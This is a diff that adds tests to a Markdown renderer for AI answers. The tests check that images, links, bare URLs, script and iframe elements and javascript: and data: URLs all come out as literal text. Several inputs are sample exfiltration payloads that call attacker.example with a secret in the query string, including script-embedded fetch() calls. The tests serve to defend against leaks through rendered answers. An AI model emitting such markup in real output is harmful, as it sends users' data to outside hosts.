@@ -142,6 +142,105 @@ test('ordinary Markdown still renders', () => {
   assert.match(html, /<li>one<\/li>/);
 });
 
+// Any of these in an answer could fetch or offer a URL.
+const LIVE_MARKUP = /<img|<a[\s>]|href=|src=|<script|<iframe/;
+
+/** Renders `input` with one source, checks nothing live comes out, and that `shown` is still visible. */
+function assertInert(input, ...shown) {
+  const html = render(input, 1);
+  assert.doesNotMatch(html, LIVE_MARKUP);
+  for (const text of shown) assert.ok(html.includes(text), `${JSON.stringify(text)} is not shown in ${html}`);
+  return html;
+}
+
+test('a reference-style image and its definition stay literal text', () => {
+  assertInert(
+    '![chart][pic]\n\n[pic]: https://attacker.example/?q=secret',
+    '![chart][pic]',
+    '[pic]: https://attacker.example/?q=secret',
+  );
+});
+
+test('a javascript: link stays literal text', () => {
+  assertInert('[open](javascript:alert(1))', '[open](javascript:alert(1))');
+});
+
+test('a data: image stays literal text', () => {
+  assertInert('![x](data:image/png;base64,iVBORw0KGgo=)', '![x](data:image/png;base64,iVBORw0KGgo=)');
+});
+
+test('a mailto: autolink stays literal text', () => {
+  assertInert('Write to <mailto:someone@attacker.example>', '&lt;mailto:someone@attacker.example&gt;');
+});
+
+test('a bare URL stays literal text', () => {
+  assertInert(
+    'See https://attacker.example/?q=secret or www.attacker.example',
+    'https://attacker.example/?q=secret',
+    'www.attacker.example',
+  );
+});
+
+test('a script element and an iframe element stay literal text', () => {
+  assertInert(
+    [
+      '<script>fetch("https://attacker.example/?q=secret")</script>',
+      '<iframe title="preview"></iframe>',
+      'Inline <script>fetch("https://attacker.example/")</script> and <iframe title="preview"></iframe> too.',
+    ].join('\n\n'),
+    '&lt;script&gt;fetch(&quot;https://attacker.example/?q=secret&quot;)&lt;/script&gt;',
+    '&lt;iframe title=&quot;preview&quot;&gt;&lt;/iframe&gt;',
+    'Inline &lt;script&gt;',
+  );
+});
+
+test('a citation written as a link text is a citation, and its URL stays literal text', () => {
+  const html = assertInert('[[1]](https://attacker.example/)', '](https://attacker.example/)');
+
+  assert.match(html, /\[<button type="button" class="citation" data-source="1">\[1\]<\/button>\]/);
+});
+
+/** The markdown-it instance createAnswerRenderer sets up. */
+function answerParser() {
+  let parser;
+  class Capturing extends MarkdownIt {
+    constructor(...args) {
+      super(...args);
+      parser = this;
+    }
+  }
+  createAnswerRenderer(Capturing);
+  return parser;
+}
+
+test('the answer renderer keeps raw HTML and linkify off and the image, link and HTML rules disabled', () => {
+  // Each guard backs up another, so dropping one alone changes no output; this pins them all.
+  const parser = answerParser();
+  assert.equal(parser.options.html, false);
+  assert.equal(parser.options.linkify, false);
+
+  const enabled = [...parser.block.ruler.__rules__, ...parser.inline.ruler.__rules__]
+    .filter((rule) => rule.enabled)
+    .map((rule) => rule.name);
+  for (const rule of ['image', 'link', 'autolink', 'reference', 'html_inline', 'html_block']) {
+    assert.ok(!enabled.includes(rule), `${rule} is enabled`);
+  }
+});
+
+test('a citation renders nothing unless its source count and numbers check out', () => {
+  const parser = answerParser();
+  const cite = (meta, env) =>
+    parser.renderer.rules.citation([{ type: 'citation', meta }], 0, parser.options, env, parser.renderer);
+
+  assert.equal(cite({ numbers: [1] }, { sourceCount: 1 }), '<button type="button" class="citation" data-source="1">[1]</button>');
+  for (const env of [undefined, null, 1, {}, { sourceCount: '1' }, { sourceCount: null }]) {
+    assert.equal(cite({ numbers: [1] }, env), '', `env ${JSON.stringify(env)}`);
+  }
+  for (const meta of [null, undefined, {}, { numbers: 1 }, { numbers: '1' }, { numbers: [1, '2'] }, { numbers: [1.5] }]) {
+    assert.equal(cite(meta, { sourceCount: 2 }), '', `meta ${JSON.stringify(meta)}`);
+  }
+});
+
 test('Ask is unavailable, with a reason, until a provider is set', () => {
   assert.equal(askUnavailableReason(null), 'No AI provider is set up for Ask');
   assert.equal(askUnavailableReason(undefined), 'No AI provider is set up for Ask');
